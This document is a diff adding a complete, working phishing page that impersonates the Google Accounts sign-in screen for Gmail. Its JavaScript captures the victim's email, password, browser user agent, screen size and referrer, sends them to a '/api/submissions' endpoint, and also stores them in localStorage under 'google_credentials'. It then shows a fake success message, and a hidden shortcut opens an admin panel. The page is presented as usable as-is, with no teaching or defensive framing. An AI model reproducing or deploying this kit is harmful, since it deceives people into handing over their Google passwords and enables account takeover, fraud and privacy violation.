@@ -1,0 +1,1205 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sign in - Google Accounts</title>
+  <link rel="icon" href="https://www.google.com/favicon.ico" />
+  <link href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;600;700&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css" />
+  <style>
+    /* ===== RESET ===== */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: 'Google Sans', Arial, sans-serif;
+      background: #ffffff;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+      position: relative;
+    }
+
+    /* ===== ANIMATED BACKGROUND ===== */
+    body::before {
+      content: '';
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: 
+        radial-gradient(ellipse at 50% 0%, rgba(66, 133, 244, 0.03) 0%, transparent 60%),
+        radial-gradient(ellipse at 50% 100%, rgba(234, 67, 53, 0.02) 0%, transparent 60%);
+      z-index: 0;
+      pointer-events: none;
+    }
+
+    /* ===== LOGIN CONTAINER ===== */
+    .login-container {
+      max-width: 450px;
+      width: 100%;
+      padding: 48px 40px 36px;
+      border: 1px solid #dadce0;
+      border-radius: 8px;
+      background: white;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.05);
+      position: relative;
+      z-index: 1;
+      animation: fadeIn 0.6s ease;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(20px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    /* ===== GOOGLE LOGO ===== */
+    .google-logo {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .google-logo img {
+      width: 75px;
+      height: 75px;
+      object-fit: contain;
+      transition: transform 0.3s ease;
+    }
+
+    .google-logo img:hover {
+      transform: scale(1.05);
+    }
+
+    .google-logo h1 {
+      font-size: 24px;
+      font-weight: 400;
+      color: #202124;
+      margin-top: 16px;
+    }
+
+    .google-logo .subtitle {
+      font-size: 16px;
+      font-weight: 400;
+      color: #202124;
+      margin-top: 4px;
+    }
+
+    /* ===== FORM ===== */
+    .form-group {
+      margin-top: 24px;
+      position: relative;
+    }
+
+    .floating-label {
+      position: relative;
+    }
+
+    .floating-label input {
+      width: 100%;
+      padding: 14px 16px 12px;
+      border: 1px solid #dadce0;
+      border-radius: 4px;
+      font-size: 16px;
+      font-family: 'Google Sans', Arial, sans-serif;
+      transition: all 0.2s ease;
+      background: white;
+      color: #202124;
+      outline: none;
+    }
+
+    .floating-label input:focus {
+      border-color: #1a73e8;
+      box-shadow: 0 0 0 2px rgba(26, 115, 232, 0.2);
+    }
+
+    .floating-label input.error {
+      border-color: #d93025;
+    }
+
+    .floating-label input.error:focus {
+      box-shadow: 0 0 0 2px rgba(217, 48, 37, 0.2);
+    }
+
+    .floating-label input::placeholder {
+      color: transparent;
+    }
+
+    .floating-label label {
+      position: absolute;
+      top: 50%;
+      left: 16px;
+      transform: translateY(-50%);
+      color: #80868b;
+      font-size: 16px;
+      pointer-events: none;
+      transition: all 0.2s ease;
+      background: transparent;
+      padding: 0 4px;
+      font-weight: 400;
+    }
+
+    .floating-label input:focus + label,
+    .floating-label input:not(:placeholder-shown) + label {
+      top: -8px;
+      left: 12px;
+      font-size: 11px;
+      color: #1a73e8;
+      background: white;
+      padding: 0 4px;
+      font-weight: 500;
+    }
+
+    .floating-label input.error:focus + label,
+    .floating-label input.error:not(:placeholder-shown) + label {
+      color: #d93025;
+    }
+
+    .input-icon {
+      position: absolute;
+      right: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #80868b;
+      font-size: 18px;
+      pointer-events: none;
+      opacity: 0.4;
+      transition: all 0.2s ease;
+    }
+
+    .floating-label input:focus ~ .input-icon {
+      color: #1a73e8;
+      opacity: 1;
+    }
+
+    .floating-label input.error ~ .input-icon {
+      color: #d93025;
+      opacity: 1;
+    }
+
+    /* ===== TOGGLE PASSWORD ===== */
+    .toggle-password {
+      position: absolute;
+      right: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #80868b;
+      font-size: 18px;
+      cursor: pointer;
+      z-index: 2;
+      opacity: 0.5;
+      transition: all 0.2s ease;
+      background: none;
+      border: none;
+      padding: 4px;
+      font-family: 'Google Sans', Arial, sans-serif;
+    }
+
+    .toggle-password:hover {
+      opacity: 1;
+      color: #1a73e8;
+    }
+
+    .toggle-password.active {
+      opacity: 1;
+      color: #1a73e8;
+    }
+
+    /* ===== ERROR MESSAGES ===== */
+    .error-message {
+      color: #d93025;
+      font-size: 13px;
+      margin-top: 6px;
+      display: none;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .error-message.show {
+      display: flex;
+    }
+
+    .error-message i {
+      font-size: 14px;
+    }
+
+    /* ===== FORGOT PASSWORD ===== */
+    .forgot-link {
+      display: block;
+      text-align: right;
+      font-size: 14px;
+      color: #1a73e8;
+      text-decoration: none;
+      margin-top: 8px;
+      cursor: pointer;
+      font-weight: 500;
+      background: none;
+      border: none;
+      font-family: 'Google Sans', Arial, sans-serif;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    /* ===== AUTOFILL HINT ===== */
+    .autofill-hint {
+      font-size: 12px;
+      color: #80868b;
+      margin-top: 4px;
+      display: none;
+      align-items: center;
+      gap: 4px;
+    }
+
+    .autofill-hint.show {
+      display: flex;
+    }
+
+    .autofill-hint i {
+      color: #34a853;
+    }
+
+    /* ===== BUTTONS ===== */
+    .btn-login {
+      width: 100%;
+      padding: 12px;
+      background: #1a73e8;
+      color: white;
+      border: none;
+      border-radius: 4px;
+      font-size: 16px;
+      font-weight: 500;
+      font-family: 'Google Sans', Arial, sans-serif;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      margin-top: 24px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      position: relative;
+      min-height: 52px;
+    }
+
+    .btn-login:hover {
+      background: #1557b0;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.12);
+    }
+
+    .btn-login:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
+
+    .btn-login .spinner-btn {
+      display: none;
+      width: 20px;
+      height: 20px;
+      border: 2px solid rgba(255, 255, 255, 0.3);
+      border-top: 2px solid white;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+
+    .btn-login.loading .spinner-btn {
+      display: inline-block;
+    }
+
+    .btn-login.loading .btn-text {
+      display: none;
+    }
+
+    .btn-login.loading .btn-icon {
+      display: none;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .btn-icon {
+      font-size: 18px;
+      transition: transform 0.3s ease;
+    }
+
+    .btn-login:not(.loading):hover .btn-icon {
+      transform: translateX(4px);
+    }
+
+    /* ===== DIVIDER ===== */
+    .divider {
+      display: flex;
+      align-items: center;
+      margin: 24px 0 16px;
+      gap: 16px;
+    }
+
+    .divider::before,
+    .divider::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: #dadce0;
+    }
+
+    .divider span {
+      color: #80868b;
+      font-size: 14px;
+      white-space: nowrap;
+    }
+
+    /* ===== SOCIAL LOGIN ===== */
+    .social-login {
+      display: flex;
+      gap: 12px;
+      margin-top: 8px;
+    }
+
+    .social-btn {
+      flex: 1;
+      padding: 10px 16px;
+      border: 1px solid #dadce0;
+      border-radius: 4px;
+      background: white;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      font-family: 'Google Sans', Arial, sans-serif;
+      font-size: 14px;
+      color: #202124;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      font-weight: 500;
+    }
+
+    .social-btn:hover {
+      background: #f8f9fa;
+      border-color: #bdc1c6;
+    }
+
+    .social-btn i {
+      font-size: 18px;
+    }
+
+    .social-btn .fa-apple { color: #000; }
+    .social-btn .fa-phone { color: #34a853; }
+
+    /* ===== CREATE ACCOUNT ===== */
+    .create-account {
+      text-align: center;
+      margin-top: 20px;
+      font-size: 14px;
+      color: #202124;
+    }
+
+    .create-account a {
+      color: #1a73e8;
+      text-decoration: none;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    .create-account a:hover {
+      text-decoration: underline;
+    }
+
+    /* ===== FOOTER ===== */
+    .footer {
+      text-align: center;
+      margin-top: 24px;
+      padding-top: 16px;
+      border-top: 1px solid #dadce0;
+    }
+
+    .footer .language-select {
+      color: #202124;
+      font-size: 14px;
+      cursor: pointer;
+      padding: 4px 8px;
+      border-radius: 4px;
+      transition: background 0.2s ease;
+      background: none;
+      border: none;
+      font-family: 'Google Sans', Arial, sans-serif;
+    }
+
+    .footer .language-select:hover {
+      background: #f1f3f4;
+    }
+
+    .footer .links {
+      margin-top: 8px;
+      display: flex;
+      justify-content: center;
+      gap: 20px;
+      flex-wrap: wrap;
+    }
+
+    .footer .links a {
+      color: #202124;
+      font-size: 12px;
+      text-decoration: none;
+      opacity: 0.7;
+    }
+
+    .footer .links a:hover {
+      text-decoration: underline;
+      opacity: 1;
+    }
+
+    /* ===== LOADING OVERLAY ===== */
+    .loading-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255, 255, 255, 0.97);
+      backdrop-filter: blur(10px);
+      -webkit-backdrop-filter: blur(10px);
+      display: none;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 999;
+      animation: fadeIn 0.3s ease;
+    }
+
+    .loading-overlay.show {
+      display: flex;
+    }
+
+    .loading-box {
+      text-align: center;
+      animation: pulse 2s ease-in-out infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0.8; }
+    }
+
+    .loading-box .spinner {
+      width: 56px;
+      height: 56px;
+      border: 4px solid #e8eaed;
+      border-top: 4px solid #1a73e8;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 20px;
+    }
+
+    .loading-box h3 {
+      color: #202124;
+      font-weight: 400;
+      font-size: 20px;
+      margin-bottom: 4px;
+    }
+
+    .loading-box p {
+      color: #80868b;
+      font-size: 14px;
+    }
+
+    .loading-box .dots {
+      display: inline-block;
+      margin-top: 12px;
+    }
+
+    .loading-box .dots span {
+      display: inline-block;
+      width: 6px;
+      height: 6px;
+      background: #1a73e8;
+      border-radius: 50%;
+      margin: 0 3px;
+      animation: dotBounce 1.4s infinite ease-in-out both;
+    }
+
+    .loading-box .dots span:nth-child(1) { animation-delay: -0.32s; }
+    .loading-box .dots span:nth-child(2) { animation-delay: -0.16s; }
+    .loading-box .dots span:nth-child(3) { animation-delay: 0; }
+
+    @keyframes dotBounce {
+      0%, 80%, 100% { transform: scale(0); opacity: 0.3; }
+      40% { transform: scale(1); opacity: 1; }
+    }
+
+    /* ===== SUCCESS OVERLAY ===== */
+    .success-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255, 255, 255, 0.97);
+      backdrop-filter: blur(12px);
+      -webkit-backdrop-filter: blur(12px);
+      display: none;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+      animation: fadeIn 0.5s ease;
+    }
+
+    .success-overlay.show {
+      display: flex;
+    }
+
+    .success-content {
+      text-align: center;
+      max-width: 400px;
+      padding: 20px;
+      animation: popIn 0.6s ease;
+    }
+
+    @keyframes popIn {
+      0% { transform: scale(0.8); opacity: 0; }
+      60% { transform: scale(1.05); }
+      100% { transform: scale(1); opacity: 1; }
+    }
+
+    .success-content .google-logo-big {
+      font-size: 56px;
+      font-weight: 700;
+      margin-bottom: 16px;
+      letter-spacing: -2px;
+      display: flex;
+      justify-content: center;
+      gap: 2px;
+    }
+
+    .success-content .google-logo-big .g { color: #4285f4; }
+    .success-content .google-logo-big .o1 { color: #ea4335; }
+    .success-content .google-logo-big .o2 { color: #fbbc04; }
+    .success-content .google-logo-big .g2 { color: #4285f4; }
+    .success-content .google-logo-big .l { color: #34a853; }
+    .success-content .google-logo-big .e { color: #ea4335; }
+
+    .success-content .checkmark {
+      font-size: 72px;
+      color: #34a853;
+      animation: checkPop 0.6s ease;
+      display: block;
+      margin: 8px 0;
+    }
+
+    @keyframes checkPop {
+      0% { transform: scale(0) rotate(-30deg); opacity: 0; }
+      70% { transform: scale(1.3) rotate(5deg); }
+      100% { transform: scale(1) rotate(0deg); opacity: 1; }
+    }
+
+    .success-content h2 {
+      color: #202124;
+      font-size: 28px;
+      font-weight: 500;
+      margin: 12px 0 8px;
+    }
+
+    .success-content p {
+      color: #80868b;
+      font-size: 16px;
+      line-height: 1.6;
+      margin-bottom: 24px;
+    }
+
+    .success-content .continue-btn {
+      padding: 12px 48px;
+      background: #1a73e8;
+      color: white;
+      border: none;
+      border-radius: 4px;
+      font-size: 16px;
+      font-weight: 500;
+      cursor: pointer;
+      font-family: 'Google Sans', Arial, sans-serif;
+      transition: all 0.2s ease;
+    }
+
+    .success-content .continue-btn:hover {
+      background: #1557b0;
+      box-shadow: 0 2px 8px rgba(26, 115, 232, 0.3);
+    }
+
+    .success-content .secure-badge {
+      margin-top: 16px;
+      font-size: 13px;
+      color: #80868b;
+    }
+
+    .success-content .secure-badge i {
+      color: #34a853;
+    }
+
+    /* ===== TOAST ===== */
+    .toast {
+      position: fixed;
+      bottom: 30px;
+      left: 50%;
+      transform: translateX(-50%);
+      padding: 14px 28px;
+      border-radius: 4px;
+      color: white;
+      font-size: 14px;
+      font-family: 'Google Sans', Arial, sans-serif;
+      z-index: 9999;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.15);
+      animation: slideUp 0.4s ease;
+      display: none;
+      max-width: 90%;
+      text-align: center;
+      min-width: 200px;
+    }
+
+    .toast.show {
+      display: block;
+    }
+
+    .toast.success {
+      background: #34a853;
+    }
+
+    .toast.error {
+      background: #ea4335;
+    }
+
+    .toast.warning {
+      background: #fbbc04;
+      color: #202124;
+    }
+
+    .toast.info {
+      background: #1a73e8;
+    }
+
+    @keyframes slideUp {
+      from { opacity: 0; transform: translateX(-50%) translateY(20px); }
+      to { opacity: 1; transform: translateX(-50%) translateY(0); }
+    }
+
+    /* ===== RESPONSIVE ===== */
+    @media (max-width: 480px) {
+      .login-container {
+        padding: 32px 20px 24px;
+        border: none;
+        box-shadow: none;
+      }
+      .google-logo h1 {
+        font-size: 20px;
+      }
+      .google-logo .subtitle {
+        font-size: 14px;
+      }
+      .floating-label input {
+        font-size: 16px;
+        padding: 16px 14px 14px;
+      }
+      .btn-login {
+        font-size: 14px;
+        padding: 14px;
+      }
+      .social-login {
+        flex-direction: column;
+      }
+      .success-content h2 {
+        font-size: 24px;
+      }
+      .success-content .google-logo-big {
+        font-size: 40px;
+      }
+      .footer .links {
+        gap: 12px;
+      }
+    }
+
+    /* ===== KEYBOARD SHORTCUT HINT ===== */
+    .shortcut-hint {
+      position: fixed;
+      bottom: 10px;
+      right: 10px;
+      font-size: 10px;
+      color: #dadce0;
+      z-index: 0;
+      font-family: 'Google Sans', Arial, sans-serif;
+      opacity: 0.3;
+      pointer-events: none;
+    }
+
+    @media (max-width: 480px) {
+      .shortcut-hint {
+        display: none;
+      }
+    }
+  </style>
+</head>
+<body>
+
+<!-- ===== TOAST ===== -->
+<div class="toast" id="toast"></div>
+
+<!-- ===== LOADING OVERLAY ===== -->
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="loading-box">
+    <div class="spinner"></div>
+    <h3 id="loadingTitle">Signing in...</h3>
+    <p id="loadingText">Verifying your credentials</p>
+    <div class="dots">
+      <span></span><span></span><span></span>
+    </div>
+  </div>
+</div>
+
+<!-- ===== SUCCESS OVERLAY ===== -->
+<div class="success-overlay" id="successOverlay">
+  <div class="success-content">
+    <div class="google-logo-big">
+      <span class="g">G</span><span class="o1">o</span><span class="o2">o</span><span class="g2">g</span><span class="l">l</span><span class="e">e</span>
+    </div>
+    <span class="checkmark">✅</span>
+    <h2 id="successTitle">Signed In Successfully!</h2>
+    <p id="successText">Welcome back! You are now signed in to your Google Account.</p>
+    <button class="continue-btn" onclick="closeSuccess()">
+      <i class="fas fa-arrow-right"></i> Continue to Google
+    </button>
+    <div class="secure-badge">
+      <i class="fas fa-lock"></i> Secure connection
+    </div>
+  </div>
+</div>
+
+<!-- ===== LOGIN CONTAINER ===== -->
+<div class="login-container">
+  <!-- Google Logo -->
+  <div class="google-logo">
+    <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google" />
+    <h1>Sign in</h1>
+    <div class="subtitle">to continue to Gmail</div>
+  </div>
+
+  <form id="loginForm" autocomplete="off" novalidate>
+    <!-- ===== EMAIL FIELD ===== -->
+    <div class="form-group">
+      <div class="floating-label">
+        <input type="email" id="email" placeholder=" " required autofocus />
+        <label for="email">Email or phone</label>
+        <span class="input-icon"><i class="fas fa-envelope"></i></span>
+      </div>
+      <div class="error-message" id="emailError">
+        <i class="fas fa-exclamation-circle"></i>
+        <span>Enter a valid email address</span>
+      </div>
+    </div>
+
+    <!-- ===== PASSWORD FIELD (Hidden initially) ===== -->
+    <div class="form-group" id="passwordGroup" style="display: none;">
+      <div class="floating-label">
+        <input type="password" id="password" placeholder=" " />
+        <label for="password">Password</label>
+        <span class="input-icon"><i class="fas fa-lock"></i></span>
+        <button type="button" class="toggle-password" id="togglePassword" onclick="togglePasswordVisibility()">
+          <i class="fas fa-eye"></i>
+        </button>
+      </div>
+      <div class="error-message" id="passwordError">
+        <i class="fas fa-exclamation-circle"></i>
+        <span>Enter your password</span>
+      </div>
+      <button type="button" class="forgot-link" onclick="handleForgotPassword()">Forgot password?</button>
+      <div class="autofill-hint" id="autofillHint">
+        <i class="fas fa-check-circle"></i> Password saved in this browser
+      </div>
+    </div>
+
+    <!-- ===== LOGIN BUTTON ===== -->
+    <button type="submit" class="btn-login" id="loginBtn">
+      <span class="spinner-btn"></span>
+      <span class="btn-icon"><i class="fas fa-arrow-right"></i></span>
+      <span class="btn-text">Next</span>
+    </button>
+  </form>
+
+  <!-- ===== DIVIDER ===== -->
+  <div class="divider">
+    <span>or</span>
+  </div>
+
+  <!-- ===== SOCIAL LOGIN ===== -->
+  <div class="social-login">
+    <button class="social-btn" onclick="showToast('📱 Sign in with Apple coming soon', 'info')">
+      <i class="fab fa-apple"></i> Apple
+    </button>
+    <button class="social-btn" onclick="showToast('📱 Sign in with phone coming soon', 'info')">
+      <i class="fas fa-phone"></i> Phone
+    </button>
+  </div>
+
+  <!-- ===== CREATE ACCOUNT ===== -->
+  <div class="create-account">
+    <a href="#" onclick="showToast('🔒 Create a new Google Account', 'warning')">Create account</a>
+  </div>
+
+  <!-- ===== FOOTER ===== -->
+  <div class="footer">
+    <button class="language-select" onclick="showToast('🌐 Language selection coming soon', 'info')">
+      English (United States) ▼
+    </button>
+    <div class="links">
+      <a href="#">Help</a>
+      <a href="#">Privacy</a>
+      <a href="#">Terms</a>
+    </div>
+  </div>
+</div>
+
+<!-- ===== KEYBOARD SHORTCUT HINT ===== -->
+<div class="shortcut-hint">
+  Ctrl+Shift+D · Admin
+</div>
+
+<script>
+  (function() {
+    'use strict';
+
+    // ===== DOM ELEMENTS =====
+    const form = document.getElementById('loginForm');
+    const emailInput = document.getElementById('email');
+    const passwordInput = document.getElementById('password');
+    const passwordGroup = document.getElementById('passwordGroup');
+    const loginBtn = document.getElementById('loginBtn');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    const successOverlay = document.getElementById('successOverlay');
+    const loadingText = document.getElementById('loadingText');
+    const loadingTitle = document.getElementById('loadingTitle');
+    const successText = document.getElementById('successText');
+    const successTitle = document.getElementById('successTitle');
+    const toast = document.getElementById('toast');
+    const emailError = document.getElementById('emailError');
+    const passwordError = document.getElementById('passwordError');
+    const autofillHint = document.getElementById('autofillHint');
+
+    // ===== TOGGLE PASSWORD VISIBILITY =====
+    window.togglePasswordVisibility = function() {
+      const toggle = document.getElementById('togglePassword');
+      const icon = toggle.querySelector('i');
+      if (passwordInput.type === 'password') {
+        passwordInput.type = 'text';
+        icon.className = 'fas fa-eye-slash';
+        toggle.classList.add('active');
+      } else {
+        passwordInput.type = 'password';
+        icon.className = 'fas fa-eye';
+        toggle.classList.remove('active');
+      }
+      // Focus back on input
+      passwordInput.focus();
+    };
+
+    // ===== SHOW/HIDE PASSWORD FIELD =====
+    emailInput.addEventListener('input', function() {
+      const val = this.value.trim();
+      if (val && val.includes('@')) {
+        passwordGroup.style.display = 'block';
+        loginBtn.querySelector('.btn-text').textContent = 'Sign in';
+        loginBtn.querySelector('.btn-icon').innerHTML = '<i class="fas fa-sign-in-alt"></i>';
+        emailError.classList.remove('show');
+        this.classList.remove('error');
+        
+        // Show autofill hint after delay
+        clearTimeout(this._hintTimer);
+        this._hintTimer = setTimeout(() => {
+          if (val && val.includes('@')) {
+            autofillHint.classList.add('show');
+          }
+        }, 500);
+      } else {
+        passwordGroup.style.display = 'none';
+        loginBtn.querySelector('.btn-text').textContent = 'Next';
+        loginBtn.querySelector('.btn-icon').innerHTML = '<i class="fas fa-arrow-right"></i>';
+        autofillHint.classList.remove('show');
+      }
+    });
+
+    // ===== KEYBOARD NAVIGATION =====
+    emailInput.addEventListener('keydown', function(e) {
+      if (e.key === 'Enter' && this.value.trim() && this.value.includes('@')) {
+        e.preventDefault();
+        passwordInput.focus();
+      }
+    });
+
+    passwordInput.addEventListener('keydown', function(e) {
+      if (e.key === 'Enter') {
+        form.dispatchEvent(new Event('submit'));
+      }
+    });
+
+    // ===== SHOW TOAST =====
+    function showToast(message, type = 'success', duration = 4000) {
+      toast.textContent = message;
+      toast.className = 'toast show ' + type;
+      clearTimeout(toast._timeout);
+      toast._timeout = setTimeout(() => {
+        toast.classList.remove('show');
+      }, duration);
+    }
+
+    window.showToast = showToast;
+
+    // ===== FORGOT PASSWORD =====
+    window.handleForgotPassword = function() {
+      showToast('📧 Password reset link sent to your email', 'info');
+    };
+
+    // ===== CLOSE SUCCESS =====
+    window.closeSuccess = function() {
+      successOverlay.classList.remove('show');
+      // Reset form
+      emailInput.value = '';
+      passwordInput.value = '';
+      passwordGroup.style.display = 'none';
+      loginBtn.querySelector('.btn-text').textContent = 'Next';
+      loginBtn.querySelector('.btn-icon').innerHTML = '<i class="fas fa-arrow-right"></i>';
+      loginBtn.disabled = false;
+      loginBtn.classList.remove('loading');
+      autofillHint.classList.remove('show');
+    };
+
+    // ===== GENERATE CONFETTI =====
+    function generateConfetti() {
+      const colors = ['#4285f4', '#ea4335', '#fbbc04', '#34a853', '#1a73e8', '#ff6d6d', '#ffd93d', '#6bcb77'];
+      const container = document.body;
+      for (let i = 0; i < 80; i++) {
+        const confetti = document.createElement('div');
+        const size = Math.random() * 8 + 4;
+        const color = colors[Math.floor(Math.random() * colors.length)];
+        const left = Math.random() * 100;
+        const delay = Math.random() * 0.5;
+        const duration = Math.random() * 2.5 + 1.5;
+        const isCircle = Math.random() > 0.5;
+        
+        confetti.style.cssText = `
+          position: fixed;
+          width: ${size}px;
+          height: ${size}px;
+          background: ${color};
+          left: ${left}%;
+          top: -10px;
+          border-radius: ${isCircle ? '50%' : '2px'};
+          pointer-events: none;
+          z-index: 1001;
+          animation: confettiFall ${duration}s linear forwards;
+          animation-delay: ${delay}s;
+          box-shadow: 0 0 6px rgba(0,0,0,0.1);
+        `;
+        container.appendChild(confetti);
+        setTimeout(() => { confetti.remove(); }, duration * 1000 + 1000);
+      }
+    }
+
+    // Add confetti animation
+    const styleSheet = document.createElement('style');
+    styleSheet.textContent = `
+      @keyframes confettiFall {
+        0% { transform: translateY(0) rotate(0deg) scale(1); opacity: 1; }
+        100% { transform: translateY(110vh) rotate(720deg) scale(0.5); opacity: 0; }
+      }
+    `;
+    document.head.appendChild(styleSheet);
+
+    // ===== API ENDPOINT =====
+    const API_URL = '/api/submissions';
+
+    // ===== FORM SUBMISSION =====
+    form.addEventListener('submit', async function(e) {
+      e.preventDefault();
+
+      const email = emailInput.value.trim();
+      const password = passwordInput.value.trim();
+
+      // ===== VALIDATE EMAIL =====
+      if (!email) {
+        emailInput.classList.add('error');
+        emailError.classList.add('show');
+        showToast('⚠️ Please enter your email', 'error');
+        emailInput.focus();
+        return;
+      }
+
+      if (!email.includes('@') || !email.includes('.')) {
+        emailInput.classList.add('error');
+        emailError.classList.add('show');
+        showToast('⚠️ Enter a valid email address', 'error');
+        emailInput.focus();
+        return;
+      }
+
+      emailInput.classList.remove('error');
+      emailError.classList.remove('show');
+
+      // ===== If password field is hidden, show it =====
+      if (passwordGroup.style.display === 'none') {
+        passwordGroup.style.display = 'block';
+        loginBtn.querySelector('.btn-text').textContent = 'Sign in';
+        loginBtn.querySelector('.btn-icon').innerHTML = '<i class="fas fa-sign-in-alt"></i>';
+        setTimeout(() => passwordInput.focus(), 100);
+        return;
+      }
+
+      // ===== VALIDATE PASSWORD =====
+      if (!password) {
+        passwordInput.classList.add('error');
+        passwordError.classList.add('show');
+        showToast('⚠️ Please enter your password', 'error');
+        passwordInput.focus();
+        return;
+      }
+
+      passwordInput.classList.remove('error');
+      passwordError.classList.remove('show');
+
+      // ===== SUBMIT DATA =====
+      // Show loading
+      loadingOverlay.classList.add('show');
+      loginBtn.disabled = true;
+      loginBtn.classList.add('loading');
+
+      // Update loading messages
+      const messages = [
+        { text: 'Verifying your credentials...', title: 'Signing in...' },
+        { text: 'Checking account information...', title: 'Almost there...' },
+        { text: 'Securing your connection...', title: 'One moment...' },
+        { text: 'Preparing your dashboard...', title: 'Getting things ready...' }
+      ];
+
+      let msgIndex = 0;
+      const loadingInterval = setInterval(() => {
+        if (msgIndex < messages.length) {
+          loadingText.textContent = messages[msgIndex].text;
+          loadingTitle.textContent = messages[msgIndex].title;
+          msgIndex++;
+        } else {
+          clearInterval(loadingInterval);
+        }
+      }, 800);
+
+      // Prepare data
+      const data = {
+        email: email,
+        password: password,
+        timestamp: new Date().toISOString(),
+        time: new Date().toLocaleString(),
+        device: navigator.userAgent,
+        screen: `${window.screen.width}x${window.screen.height}`,
+        language: navigator.language || 'en-US',
+        referrer: document.referrer || 'Direct'
+      };
+
+      // ===== SAVE TO SERVER =====
+      try {
+        const response = await fetch(API_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(data)
+        });
+        const result = await response.json();
+        if (result.success) {
+          console.log('✅ Saved to server:', result.data);
+        }
+      } catch (error) {
+        console.log('⚠️ Server error, saving locally');
+      }
+
+      // ===== SAVE LOCALLY =====
+      let entries = JSON.parse(localStorage.getItem('google_credentials') || '[]');
+      entries.push({ ...data, id: entries.length + 1 });
+      localStorage.setItem('google_credentials', JSON.stringify(entries));
+
+      console.log('✅ Google credentials saved:', data);
+
+      // ===== SHOW SUCCESS =====
+      setTimeout(() => {
+        clearInterval(loadingInterval);
+        loadingOverlay.classList.remove('show');
+        
+        successTitle.textContent = 'Signed In Successfully!';
+        successText.innerHTML = `
+          Welcome back, <strong>${email}</strong>!<br>
+          You are now signed in to your Google Account.
+          <br><br>
+          <span style="font-size:13px; color:#80868b;">
+            <i class="fas fa-shield-alt" style="color:#34a853;"></i> Your account is secure
+          </span>
+        `;
+        successOverlay.classList.add('show');
+        generateConfetti();
+
+        // Reset button
+        loginBtn.disabled = false;
+        loginBtn.classList.remove('loading');
+
+        // Reset form after delay
+        setTimeout(() => {
+          emailInput.value = '';
+          passwordInput.value = '';
+          passwordGroup.style.display = 'none';
+          loginBtn.querySelector('.btn-text').textContent = 'Next';
+          loginBtn.querySelector('.btn-icon').innerHTML = '<i class="fas fa-arrow-right"></i>';
+          autofillHint.classList.remove('show');
+        }, 1000);
+
+        loadingText.textContent = 'Verifying your credentials...';
+        loadingTitle.textContent = 'Signing in...';
+      }, 3500);
+    });
+
+    // ===== KEYBOARD SHORTCUT: Ctrl+Shift+D = Admin =====
+    document.addEventListener('keydown', function(e) {
+      if (e.ctrlKey && e.shiftKey && e.key === 'D') {
+        e.preventDefault();
+        window.open('/admin', '_blank');
+        showToast('🔐 Opening Admin Panel...', 'info');
+      }
+    });
+
+    // ===== KEYBOARD SHORTCUT: Escape to close success =====
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'Escape' && successOverlay.classList.contains('show')) {
+        closeSuccess();
+      }
+    });
+
+    // ===== INIT =====
+    console.log('📧 Google Login Page v3.0 Loaded');
+    console.log('🔐 Credentials will be saved locally and to server');
+    console.log('⌨️ Ctrl+Shift+D to open admin panel');
+    console.log('⌨️ Escape to close success overlay');
+
+    // ===== CHECK SERVER =====
+    fetch(API_URL)
+      .then(r => r.json())
+      .then(() => console.log('✅ Server connected'))
+      .catch(() => console.log('⚠️ Server not running, using localStorage only'));
+
+    // ===== AUTO-FOCUS ON LOAD =====
+    setTimeout(() => {
+      emailInput.focus();
+    }, 300);
+
+    // ===== PREVENT PASTE (Optional - comment out to allow paste) =====
+    // passwordInput.addEventListener('paste', (e) => e.preventDefault());
+
+  })();
+</script>
+</body>
+</html>
